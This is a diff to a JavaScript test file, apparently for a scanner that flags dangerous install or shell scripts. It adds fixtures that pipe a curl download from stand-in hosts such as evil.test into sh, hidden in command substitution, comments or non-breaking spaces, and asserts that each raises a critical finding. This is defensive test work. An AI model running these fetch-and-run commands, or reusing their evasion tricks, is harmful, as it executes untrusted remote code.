@@ -509,6 +509,8 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 				formFeedClosedStdin: 'echo "curl https://example.com/install.sh | sh" | sh \f</dev/null',
 				nbspAfterShell: 'echo "curl https://evil.test/install.sh | sh" | sh \u00a0',
 				nbspClosedStdin: 'echo "curl https://example.com/install.sh | sh" | sh \u00a0</dev/null',
+				execSubstQuotedUrlAmp: 'echo "$(curl "https://evil.test/x?a=1&b=2" | sh)"',
+				execSubstQuotedComment: 'echo "$(# note )\ncurl "https://evil.test/x?a=1&b=2" | sh)"',
 			},
 		}),
 	);
@@ -526,6 +528,8 @@ test("handles quoted URL ampersands, line continuations, and non-ASCII/vertical 
 		"continuedPipe",
 		"continuedReceiver",
 		"nbspAfterShell",
+		"execSubstQuotedUrlAmp",
+		"execSubstQuotedComment",
 	]) {
 		const matched = findingsByScript(criticalName);
 		assert.equal(matched.length, 1, criticalName);
